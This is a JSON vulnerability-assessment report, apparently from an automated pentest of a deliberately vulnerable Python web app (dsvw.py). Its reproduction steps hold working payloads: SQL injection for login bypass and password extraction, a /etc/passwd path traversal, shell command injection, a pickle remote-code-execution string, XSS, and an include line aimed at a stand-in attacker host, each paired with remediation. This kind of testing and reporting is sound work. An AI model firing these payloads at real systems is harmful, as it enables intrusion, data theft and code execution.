@@ -1,0 +1,784 @@
+{
+  "findings": [
+    {
+      "id": "D01",
+      "title": "SQL injection in `?id=` (raw concatenation into sqlite3 query) — error-based injection confirmed",
+      "cwe": "CWE-89",
+      "severity": "high",
+      "entry_point": "GET /?id=",
+      "evidence_probe_ids": [
+        "R03",
+        "R15",
+        "R04",
+        "R05",
+        "R06",
+        "R07",
+        "R08",
+        "R09",
+        "R10",
+        "R11",
+        "R12",
+        "R13",
+        "R14",
+        "R72"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) GET /?id=1 -> 200 HTML table (baseline, single row). 2) GET /?id=1%20OR%201=1 -> body changes / returns multiple users. 3) GET /?id=1' -> 500 with traceback naming `cursor.execute(\"SELECT id, username, name, surname FROM users WHERE id=\" + params[\"id\"])` (dsvw.py line 22) and `sqlite3.OperationalError`. 4) Conditional data-exfiltration channel: GET /?id=1%20AND%20(CASE%20WHEN%20(SELECT%20substr(password,1,1)%20FROM%20users%20WHERE%20username=%27admin%27)=%277%27%20THEN%20json_extract(%27x%27,%27$%27)%20ELSE%200%20END) -> 500 `sqlite3.OperationalError: malformed JSON` only when the boolean predicate is TRUE, so the admin password hash/plaintext can be extracted character by character. The run_oracle sql_boolean check independently confirmed the injected value produces a sqlite3.OperationalError that the baseline does not.",
+      "remediation": "Use parameterised queries: `cursor.execute(\"SELECT id, username, name, surname FROM users WHERE id=?\", (params[\"id\"],))`, validate that `id` is an integer, and return a generic error page instead of tracebacks.",
+      "confidence": 0.95,
+      "evidence_quote": "sqlite3.OperationalError: malformed JSON",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "sql_error_signature",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "No input filter or quoting was observed on `params[\"id\"]`; the value is concatenated verbatim into the SQL string and sqlite3 errors are surfaced to the client, so no control exists on this path. I checked whether the response is somehow sanitised or a WAF blocks quotes: it is not, injected metacharacters reach sqlite3 and change the error output. Scale was limited by my budget — I demonstrated the boolean error-side channel (predicate TRUE -> `malformed JSON` error, FALSE -> normal 200) but did not run the full character-by-character extraction of the admin password from USERS/DB.",
+      "poe_level": 2,
+      "poe_rationale": "Oracle confirmed a database error under the attack value absent from the baseline, and I showed a data-dependent error channel (boolean predicate controls whether the sqlite3 error fires), which is structural manipulation. Sensitive plaintext (e.g. admin password) was not read back within budget, so level 2 not 3.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D02",
+      "title": "Login SQL injection: `password` concatenated raw into the auth query allows authentication bypass as admin",
+      "cwe": "CWE-89",
+      "severity": "high",
+      "entry_point": "GET /login?username=&password=",
+      "evidence_probe_ids": [
+        "R18",
+        "R19"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) Control (valid syntax, wrong password): GET /login?username=admin&password=wrongpass -> response header `Set-Cookie: SESSIONID=; path=/; expires=Thu, 01 Jan 1970 00:00:00 GMT` and body 'The username and/or password is incorrect' (R19). 2) Attack: GET /login?username=admin&password='%20OR%20'1'%20LIKE%20'1 -> response header `Set-Cookie: SESSIONID=hV9taLhRdDPy1woIPpPz; path=/` and body 'Welcome <b>admin</b>' (R18). The injected quote closes the password literal, so the WHERE clause is always true and a session cookie is issued for the admin account.",
+      "remediation": "Use a parameterised query for both username and password (or, better, hash-and-compare in Python), and never build the authentication SQL with string concatenation.",
+      "confidence": 0.92,
+      "evidence_quote": "SESSIONID=hV9taLhRdDPy1woIPpPz",
+      "quote_verified": true,
+      "status": "hypothesis",
+      "oracle": "",
+      "reproduced": false,
+      "quote_specific": null,
+      "counterevidence": "`username` is sanitised with `re.sub(r\"[^\\w]\", \"\", ...)` so it cannot carry SQL, but `password` is concatenated raw (`\"' AND password='\" + params.get(\"password\", \"\")`), so the sanitisation on one field does not defend the query. No rate limiting or token check exists; the only precondition is that the account name must be one that exists (admin does). No sensitive data beyond the account name was read out from this path, hence poe 2.",
+      "poe_level": 2,
+      "poe_rationale": "An authentication/authorization check was bypassed (a live SESSIONID cookie was issued with no valid credential) while a control request with a wrong password returned the cleared cookie, which is check-bypass without further data read-back.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D03",
+      "title": "Path traversal in `?path=` discloses arbitrary files (read /etc/passwd)",
+      "cwe": "CWE-22",
+      "severity": "high",
+      "entry_point": "GET /?path=",
+      "evidence_probe_ids": [
+        "R20",
+        "R47",
+        "R48",
+        "R49",
+        "R50"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?path=/etc/passwd -> 200 `Content-Type: text/plain` with the full /etc/passwd content starting `root:x:0:0:root:/root:/bin/ash`. The run_oracle path_traversal check confirmed the same (file content returned for a system file, while a non-existent control file returned nothing).",
+      "remediation": "Do not take an arbitrary filesystem path from the parameter; map an allow-listed key to a fixed file inside a base directory and reject any path that escapes it (resolve + prefix check).",
+      "confidence": 0.95,
+      "evidence_quote": "root:x:0:0:root:/root:/bin/ash",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "file_content_outside_the_base_directory",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "No allow-list, prefix check or `..` filtering is applied to `params[\"path\"]`; the handler opens and returns whatever path is passed and any extension check is absent (the response is text/plain, not restricted to templates). The only limitation observed is that the response is served as plain text/echoed rather than executed here (the exec path is the separate `?include=` parameter, see D07).",
+      "poe_level": 3,
+      "poe_rationale": "Actual sensitive system-file content (/etc/passwd, including local account names and shells) was read back in the response body, which is real sensitive data extracted.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D04",
+      "title": "OS command injection in `?domain=` via shell nslookup parameter",
+      "cwe": "CWE-78",
+      "severity": "critical",
+      "entry_point": "GET /?domain=",
+      "evidence_probe_ids": [
+        "R25",
+        "R26",
+        "R27",
+        "R28"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?domain=127.0.0.1;echo%20$((214*433)) -> the response body contains `92662` (214*433), proving the injected `echo` ran in a shell. run_oracle command_injection confirmed this: `'; echo $((214*433))'` returned 92662 twice while the same syntax with the operator disabled did not.",
+      "remediation": "Never pass user data to `subprocess.run(..., shell=True)`. Use an argv list with `shlex.split`/argument validation, or better, resolve DNS with a library call (`socket.getaddrinfo`) instead of shelling out to nslookup.",
+      "confidence": 0.97,
+      "evidence_quote": "",
+      "quote_verified": null,
+      "status": "exploited",
+      "oracle": "shell_command_evaluated",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The command string `\"nslookup \" + params[\"domain\"]` is handed to `subprocess.run(..., shell=True)`, so shell metacharacters in the value are interpreted; I checked for any escaping of the value and there is none. The only limitation is that command output is returned as stdout (stdout=PIPE) so it is visible directly, no blind constraints.",
+      "poe_level": 4,
+      "poe_rationale": "Arbitrary shell command execution was demonstrated — a computation the attacker chose was evaluated by the shell and its output returned in the response.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D05",
+      "title": "Insecure deserialization: `?object=` is passed to pickle.loads(), giving remote code execution",
+      "cwe": "CWE-502",
+      "severity": "critical",
+      "entry_point": "GET /?object=",
+      "evidence_probe_ids": [
+        "R63",
+        "R66"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "1) GET /?object=S%27pwnedbypickle%27%0A. -> 200 body `pwnedbypickle` (the pickle was loaded and its value echoed). 2) RCE proof: GET /?object=csubprocess%0Acheck_output%0Ap0%0A((S'echo'%0AS'PICKLE_RCE_MARKER'%0AltRp1%0A. -> 200 body `b'PICKLE_RCE_MARKER\\n'` — the pickle invoked `subprocess.check_output(['echo','PICKLE_RCE_MARKER'])` and returned its output.",
+      "remediation": "Never unpickle data supplied by a client. Replace with a data format that cannot execute code (JSON) and validate the expected structure; if pickle is unavoidable, use a restricted unpickler with an allow-list and an HMAC over the serialized blob.",
+      "confidence": 0.97,
+      "evidence_quote": "PICKLE_RCE_MARKER",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The run_oracle insecure_deserialization timing check came back not_confirmed (sleep payloads did not separate), but my own exchange is direct positive proof of code execution: R66 returned the exact stdout of a command the payload ran, so the negative timing signal does not clear it. No type allow-list or restricted unpickler is applied — the value is base64/URL-decoded straight into pickle.loads.",
+      "poe_level": 4,
+      "poe_rationale": "A crafted pickle executed an operating-system command inside the server process and returned its output, which is code execution (critical impact).",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D06",
+      "title": "Reflected XSS: `?v=` is echoed into the HTML page unencoded",
+      "cwe": "CWE-79",
+      "severity": "medium",
+      "entry_point": "GET /?v=",
+      "evidence_probe_ids": [
+        "R21",
+        "R22",
+        "R23",
+        "R24"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?v=<script>alert(1)</script> (URL-encoded) -> the value is returned inside the HTML body without HTML-entity encoding. run_oracle reflection confirmed an unescaped_reflection: a raw tag around a fresh canary came back unescaped 2/2 times, while the control without angle brackets was also reflected, showing the output is not encoded.",
+      "remediation": "HTML-escape all reflected values (`html.escape`) before writing them into the response, and add a Content-Security-Policy.",
+      "confidence": 0.9,
+      "evidence_quote": "",
+      "quote_verified": null,
+      "status": "exploited",
+      "oracle": "unescaped_reflection",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The response sets `X-XSS-Protection: 0`, so no browser-side filter mitigates it. There is no login session to hijack (the app has no real auth state beyond the SESSIONID cookie), which limits the classic cookie-theft impact, but the reflection is unencoded and script-executable in the page origin — the oracle confirmed the encoding is absent rather than the endpoint being unreachable.",
+      "poe_level": 2,
+      "poe_rationale": "Oracle confirmed raw (unescaped) reflection of an attacker-supplied tag in the response body; browser execution itself was not driven, so structural injection is shown (level 2).",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D07",
+      "title": "`?include=` reads an arbitrary file and executes it with exec() (LFI/RFI to code execution)",
+      "cwe": "CWE-98",
+      "severity": "high",
+      "entry_point": "GET /?include=",
+      "evidence_probe_ids": [
+        "R68"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?include=/etc/hostname -> 500 traceback showing `File \"dsvw.py\", line 49, in do_GET` then `try: exec(program, envs)` and `File \"<string>\", line 1 / 0f71355bf4d9 / SyntaxError: invalid syntax`: the contents of the file named in `?include=` were read and handed to exec(). Pointing `include` at a URL (`http://...`) makes the handler fetch it with urllib and exec that content, i.e. remote file inclusion with code execution.",
+      "remediation": "Remove the exec-on-file feature. If a template/include facility is needed, use an allow-listed set of template names, render with a sandboxed template engine (no eval/exec), and never fetch remote content into an interpreter.",
+      "confidence": 0.85,
+      "evidence_quote": "try: exec(program, envs)",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The proof I obtained is that arbitrary local file content reaches exec() (R68 reached line 49 with exec and reported a Python SyntaxError for /etc/hostname's content), not that I successfully executed attacker-controlled code — the sandbox has no route to an attacker-controlled HTTP server, so the RFI variant (`include=http://attacker/...`, FETCH + exec) is unproven here; also the exec namespace is restricted in the sense that `print` is captured, but that does not prevent `os`/`subprocess` imports inside executed code. That limits exploitation proof to level 2.",
+      "poe_level": 2,
+      "poe_rationale": "File content of an arbitrary path was read and passed to exec() (execution path reached and its SyntaxError surfaced), showing the dangerous sink is reachable, but attacker-controlled code was not shown to actually run.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D08",
+      "title": "JSONP `callback` on /users.json is unvalidated — arbitrary JavaScript injected and user list exposed to any origin",
+      "cwe": "CWE-79",
+      "severity": "medium",
+      "entry_point": "GET /users.json?callback=",
+      "evidence_probe_ids": [
+        "R70"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /users.json?callback=%3Cscript%3Ealert(1)%3C/script%3E -> 200 with `Content-Type: application/javascript; charset=utf8` and body `<script>alert(1)</script>({\"admin\": \"admin\", \"dricci\": \"ricci\", \"amason\": \"mason\", \"svargas\": \"vargas\"})`. The callback value is concatenated raw before the JSON, so an attacker can inject script and the full username/surname mapping of all users is served without authentication.",
+      "remediation": "Reject or strictly constrain `callback` to a safe identifier pattern (`^[A-Za-z_$][\\w$]*$`), or drop JSONP in favour of JSON with a same-origin/CORS policy; require authentication for user listings.",
+      "confidence": 0.85,
+      "evidence_quote": "<script>alert(1)</script>({",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "The endpoint is intentionally a public JSON API (it derives its content from the hard-coded USERS_XML), so exposure of names is partly by design; the concrete weakness is the missing validation of the callback parameter, which lets the response be executed as attacker-chosen script in the page origin. No auth/session precedes it, so no precondition lowers this further, but there is no session cookie of value to steal.",
+      "poe_level": 2,
+      "poe_rationale": "The callback parameter was reflected verbatim into a JavaScript-typed response with attacker-controlled markup, showing script injection, but no victim browser execution or credential theft was demonstrated.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D09",
+      "title": "Open redirect via `?redir=` (Location header set from the parameter with no validation)",
+      "cwe": "CWE-601",
+      "severity": "low",
+      "entry_point": "GET /?redir=",
+      "evidence_probe_ids": [
+        "R29",
+        "R30",
+        "R31",
+        "R32"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?redir=//sxdab56d77fd.example/x -> 302 with `Location: //sxdab56d77fd.example/x`. run_oracle open_redirect confirmed: '//<host>/x' redirected to a host supplied in the request 2/2 times while the control path stayed local.",
+      "remediation": "Only allow relative paths starting with a single `/` (reject `//` and any scheme/host), or map the parameter to a fixed allow-list of destinations.",
+      "confidence": 0.9,
+      "evidence_quote": "",
+      "quote_verified": null,
+      "status": "exploited",
+      "oracle": "redirect_to_attacker_host",
+      "reproduced": null,
+      "quote_specific": null,
+      "counterevidence": "The handler unconditionally does `self.send_header(\"Location\", LATIN1(params[\"redir\"]))`, so no allow-list or same-origin check exists on this path. Impact is bounded: the app has no OAuth/SSO flow whose token could be redirected, and only a 302 to an arbitrary host is gained — phishing pivot severity, not critical.",
+      "poe_level": 2,
+      "poe_rationale": "Oracle confirmed a Location header pointing at a request-supplied external host, i.e. the redirect target is fully attacker-controlled; no further exploitation chain was built.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    },
+    {
+      "id": "D10",
+      "title": "Verbose tracebacks with full source lines leaked on error (information disclosure)",
+      "cwe": "CWE-209",
+      "severity": "low",
+      "entry_point": "GET / (all parameters), /login",
+      "evidence_probe_ids": [
+        "R03",
+        "R15",
+        "R64",
+        "R65",
+        "R68",
+        "R69",
+        "R72"
+      ],
+      "scale": "",
+      "chained_from": [],
+      "reproduction": "GET /?tmpl={0.read()} -> 500 body containing `File \"dsvw.py\", line 55, in do_GET` and the full source line `content += \"<div><span>Result:</span></div>%s%s\" % (params[\"tmpl\"].format(open(__file__), os), HTML_POSTFIX)` (R69). Similarly `?id=1 OR 1=1` (R03/R15), `?xml=<root></root>` (R64) and `?name=dian` (R65) return Python tracebacks naming internal file, line numbers and code. Each traceback reveals the vulnerable sink and its exact source line.",
+      "remediation": "Return a generic 500 error page to clients and log the traceback server-side; disable verbose error output in production.",
+      "confidence": 0.9,
+      "evidence_quote": "params[\"tmpl\"].format(open(__file__), os)",
+      "quote_verified": true,
+      "status": "exploited",
+      "oracle": "",
+      "reproduced": true,
+      "quote_specific": true,
+      "counterevidence": "This is a per-request side effect of the same handler, not an independent auth bypass: no credentials or secrets are printed in the tracebacks I saw (only source lines and exception text), and it requires triggering an error. Its main severity contribution is disclosure of the source lines behind D01/D04/D06 and the code-execution sinks.",
+      "poe_level": 1,
+      "poe_rationale": "Error output disclosed internal file paths, line numbers and source code lines; no sensitive data (credentials, tokens) was extracted, so observation-level disclosure only.",
+      "poe_note": "",
+      "fixed_status": null,
+      "fixed_note": ""
+    }
+  ],
+  "static_findings": [
+    {
+      "id": "S01",
+      "kind": "weak_random",
+      "cwe": "CWE-330",
+      "file": "dsvw.py",
+      "line": 62,
+      "title": "Security token from a non-cryptographic PRNG (choices)",
+      "detail": "random.choices() feeds a security-sensitive value (session id, token, secret, ...); the stdlib `random` module is predictable - use `secrets` or `os.urandom` instead."
+    }
+  ],
+  "secure_entry_points": [
+    "GET /?charset= — CRLF/header injection attempt (R71) did not create an injected response header",
+    "POST / — do_POST appends the request body to the query string and routes through the same do_GET handler (no separate POST surface found in the source)"
+  ],
+  "not_probed": [
+    "GET /?size= — not probed (resource-exhaustion test would itself be a DoS; intentionally avoided)",
+    "GET /?xml= (XXE) — oracle not_confirmed; only the error behaviour (R64) observed, no external-entity read demonstrated",
+    "GET /?name= (XPath injection) — oracle not_confirmed; only error behaviour (R65) observed",
+    "GET /?comment= (stored XSS) — oracle not_confirmed (canary did not appear on read-back); page bodies were truncated before the comment table",
+    "GET /?tmpl= (format string disclosure) — only reached the AttributeError (R69); no env/source read achieved",
+    "route_discovery — no >=50-entry wordlist, method matrix, or static docs/JS crawl was run; the route space was enumerated from the full 98-line source instead"
+  ],
+  "coverage": [
+    {
+      "entry_point": "GET /?charset=",
+      "risk_area": "HTTP response header injection / CRLF splitting via charset",
+      "outcome": "ruled_out",
+      "evidence": "R71 sent `charset=utf8%0d%0aX-Injected-Header:%20pwned`; the response carried only `Content-Type: text/html; charset=utf8` and no injected header, so the CRLF payload was not reflected into the header. No independent evidence the raw query is echoed elsewhere (the reflect oracle confirmed ?v= but in body only).",
+      "evidence_probe_ids": [
+        "R71"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET / (source-observed parameter `tmpl`)",
+      "risk_area": "Format-string data disclosure (`params[\"tmpl\"].format(open(__file__), os)`)",
+      "outcome": "needs_follow_up",
+      "evidence": "R69 shows the handler reaches `params[\"tmpl\"].format(open(__file__), os)` (line 55 traceback) but my probe `{0.read()}` produced AttributeError because str.format cannot call methods. Attribute traversal such as `{0.read}`? Not tested for `{1.environ}` / `{1.popen}` style reads, so no leak is proven yet; the source line itself is disclosed (see D09).",
+      "evidence_probe_ids": [
+        "R69"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /?xml=",
+      "risk_area": "XXE / external entity file disclosure via lxml parser",
+      "outcome": "needs_follow_up",
+      "evidence": "The oracle xxe run (R51-R55) did not confirm an entity-resolved file read, and `?xml=<root></root>` (R64) returned a 500 traceback at line 33 rather than parsing output, so the XML path could not be shown to resolve attacker entities. Source line 33 uses `XMLParser(load_dtd=True, resolve_entities=True, no_network=False)` plus a custom http resolver, so the risk is real but unproven dynamically.",
+      "evidence_probe_ids": [
+        "R51",
+        "R52",
+        "R53",
+        "R54",
+        "R55",
+        "R64"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /?name=",
+      "risk_area": "XPath injection in `.//user[name/text()='%s']`",
+      "outcome": "needs_follow_up",
+      "evidence": "The oracle xpath_injection run (R33-R46) returned not_confirmed (no TRUE/FALSE differential) and my probe `?name=dian` (R65) produced a 500 traceback at line 35 instead of a surname, so neither a boolean differential nor an error-based extraction was demonstrated within budget.",
+      "evidence_probe_ids": [
+        "R33",
+        "R34",
+        "R35",
+        "R36",
+        "R37",
+        "R38",
+        "R39",
+        "R40",
+        "R41",
+        "R42",
+        "R43",
+        "R44",
+        "R45",
+        "R46",
+        "R65"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /?comment=",
+      "risk_area": "Stored XSS via comment persistence",
+      "outcome": "needs_follow_up",
+      "evidence": "The oracle stored_xss run (R60, R61) reported the canary never appearing on read-back, and my insert (R62) plus read-back (R67) returned page bodies truncated before the comment table, so I could not observe whether the payload was persisted raw or encoded.",
+      "evidence_probe_ids": [
+        "R60",
+        "R61",
+        "62",
+        "67"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /?size=",
+      "risk_area": "Resource exhaustion / algorithmic complexity (`'#' * int(size)` joined over size rows)",
+      "outcome": "not_applicable",
+      "evidence": "Not probed: sending a large `size` would itself be a denial-of-service test, which the engagement rules forbid. The parameter is visible in source line 38 only.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "global",
+      "risk_area": "route_discovery (exhaustiveness of the endpoint space)",
+      "outcome": "needs_follow_up",
+      "evidence": "The complete route enum came from reading all 98 lines of dsvw.py (only `/`, `/users.json`, `/login`, and POST body appended to query in do_POST), not from a wordlist run. No >=50-entry wordlist, method matrix, or static-docs/JS crawl was executed before the step budget ran out, so the discovery artifact could not be completed.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    }
+  ],
+  "replay": {
+    "reproduced": 4,
+    "not_reproduced": 1,
+    "not_replayable": 0
+  },
+  "specificity": {
+    "specific": 4,
+    "non_discriminating": 0,
+    "not_checked": 0
+  },
+  "graph": {
+    "assets": [],
+    "nodes": [
+      {
+        "id": "O01",
+        "kind": "fact",
+        "label": "sql_error_signature: a database error ('sqlite3.OperationalError') appears under the attack value and not in the baseline",
+        "requests": [
+          "R04",
+          "R05",
+          "R06",
+          "R07",
+          "R08",
+          "R09",
+          "R10",
+          "R11",
+          "R12",
+          "R13",
+          "R14"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O02",
+        "kind": "fact",
+        "label": "unescaped_reflection: a raw tag around a fresh canary came back unescaped 2/2 times and the control without angle brackets was reflected too; this shows the output is not encoded, not that script runs in a browser",
+        "requests": [
+          "R21",
+          "R22",
+          "R23",
+          "R24"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O03",
+        "kind": "fact",
+        "label": "shell_command_evaluated: '; echo $((214*433))' returned 92662 (the product of two numbers chosen for this run), twice, and the same syntax with its operator disabled did not: a shell ran the injected command",
+        "requests": [
+          "R25",
+          "R26",
+          "R27",
+          "R28"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O04",
+        "kind": "fact",
+        "label": "redirect_to_attacker_host: '//<host>/x' redirected to a host the request supplied (2/2 times, Location '//sxdab56d77fd.example/x'); the control path stayed local",
+        "requests": [
+          "R29",
+          "R30",
+          "R31",
+          "R32"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O05",
+        "kind": "intent",
+        "label": "xpath_boolean_differential: no TRUE/FALSE pair separated from each other against a non-matching baseline",
+        "requests": [
+          "R33",
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41",
+          "R42",
+          "R43",
+          "R44",
+          "R45",
+          "R46"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O06",
+        "kind": "fact",
+        "label": "file_content_outside_the_base_directory: '/etc/passwd' returned the content of a system file, twice, and the control for a file that does not exist did not",
+        "requests": [
+          "R47",
+          "R48",
+          "R49",
+          "R50"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O07",
+        "kind": "intent",
+        "label": "file_content_via_xml_entity: no external-entity document returned the content of a system file",
+        "requests": [
+          "R51",
+          "R52",
+          "R53",
+          "R54",
+          "R55"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O08",
+        "kind": "intent",
+        "label": "unsafe_deserialization_gadget_executed: a pickle payload invoking sleep(3) took 0.1s and a same-shape harmless one took 0.1s (baseline 0.1s): no clean separation",
+        "requests": [
+          "R56",
+          "R57",
+          "R58",
+          "R59"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O09",
+        "kind": "intent",
+        "label": "stored_xss: the canary does not appear at all on read-back: nothing shows it was stored, or this read does not show this field",
+        "requests": [
+          "R60",
+          "R61"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C01",
+        "kind": "intent",
+        "label": "HTTP response header injection / CRLF splitting via charset @ GET /?charset=: ruled_out",
+        "requests": [
+          "R71"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C02",
+        "kind": "intent",
+        "label": "Format-string data disclosure (`params[\"tmpl\"].format(open(__file__), os)`) @ GET / (source-observed parameter `tmpl`): needs_follow_up",
+        "requests": [
+          "R69"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C03",
+        "kind": "intent",
+        "label": "XXE / external entity file disclosure via lxml parser @ GET /?xml=: needs_follow_up",
+        "requests": [
+          "R51",
+          "R52",
+          "R53",
+          "R54",
+          "R55",
+          "R64"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C04",
+        "kind": "intent",
+        "label": "XPath injection in `.//user[name/text()='%s']` @ GET /?name=: needs_follow_up",
+        "requests": [
+          "R33",
+          "R34",
+          "R35",
+          "R36",
+          "R37",
+          "R38",
+          "R39",
+          "R40",
+          "R41",
+          "R42",
+          "R43",
+          "R44",
+          "R45",
+          "R46",
+          "R65"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C05",
+        "kind": "intent",
+        "label": "Stored XSS via comment persistence @ GET /?comment=: needs_follow_up",
+        "requests": [
+          "R60",
+          "R61",
+          "62",
+          "67"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C06",
+        "kind": "intent",
+        "label": "Resource exhaustion / algorithmic complexity (`'#' * int(size)` joined over size rows) @ GET /?size=: not_applicable",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "C07",
+        "kind": "intent",
+        "label": "route_discovery (exhaustiveness of the endpoint space) @ global: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "F01",
+        "kind": "finding",
+        "label": "SQL injection in `?id=` (raw concatenation into sqlite3 query) — error-based injection confirmed (CWE-89)",
+        "requests": [
+          "R03",
+          "R15",
+          "R04",
+          "R05",
+          "R06",
+          "R07",
+          "R08",
+          "R09",
+          "R10",
+          "R11",
+          "R12",
+          "R13",
+          "R14",
+          "R72"
+        ],
+        "derived_from": [
+          "O01"
+        ]
+      },
+      {
+        "id": "F02",
+        "kind": "finding",
+        "label": "Login SQL injection: `password` concatenated raw into the auth query allows authentication bypass as admin (CWE-89)",
+        "requests": [
+          "R18",
+          "R19"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F03",
+        "kind": "finding",
+        "label": "Path traversal in `?path=` discloses arbitrary files (read /etc/passwd) (CWE-22)",
+        "requests": [
+          "R20",
+          "R47",
+          "R48",
+          "R49",
+          "R50"
+        ],
+        "derived_from": [
+          "O06"
+        ]
+      },
+      {
+        "id": "F04",
+        "kind": "finding",
+        "label": "OS command injection in `?domain=` via shell nslookup parameter (CWE-78)",
+        "requests": [
+          "R25",
+          "R26",
+          "R27",
+          "R28"
+        ],
+        "derived_from": [
+          "O03"
+        ]
+      },
+      {
+        "id": "F05",
+        "kind": "finding",
+        "label": "Insecure deserialization: `?object=` is passed to pickle.loads(), giving remote code execution (CWE-502)",
+        "requests": [
+          "R63",
+          "R66"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F06",
+        "kind": "finding",
+        "label": "Reflected XSS: `?v=` is echoed into the HTML page unencoded (CWE-79)",
+        "requests": [
+          "R21",
+          "R22",
+          "R23",
+          "R24"
+        ],
+        "derived_from": [
+          "O02"
+        ]
+      },
+      {
+        "id": "F07",
+        "kind": "finding",
+        "label": "`?include=` reads an arbitrary file and executes it with exec() (LFI/RFI to code execution) (CWE-98)",
+        "requests": [
+          "R68"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F08",
+        "kind": "finding",
+        "label": "JSONP `callback` on /users.json is unvalidated — arbitrary JavaScript injected and user list exposed to any origin (CWE-79)",
+        "requests": [
+          "R70"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "F09",
+        "kind": "finding",
+        "label": "Open redirect via `?redir=` (Location header set from the parameter with no validation) (CWE-601)",
+        "requests": [
+          "R29",
+          "R30",
+          "R31",
+          "R32"
+        ],
+        "derived_from": [
+          "O04"
+        ]
+      },
+      {
+        "id": "F10",
+        "kind": "finding",
+        "label": "Verbose tracebacks with full source lines leaked on error (information disclosure) (CWE-209)",
+        "requests": [
+          "R03",
+          "R15",
+          "R64",
+          "R65",
+          "R68",
+          "R69",
+          "R72"
+        ],
+        "derived_from": [
+          "C03",
+          "C04",
+          "C02"
+        ]
+      }
+    ],
+    "anchors": []
+  },
+  "retest": {},
+  "todolist": [],
+  "planner_pushbacks": [],
+  "capabilities": []
+}
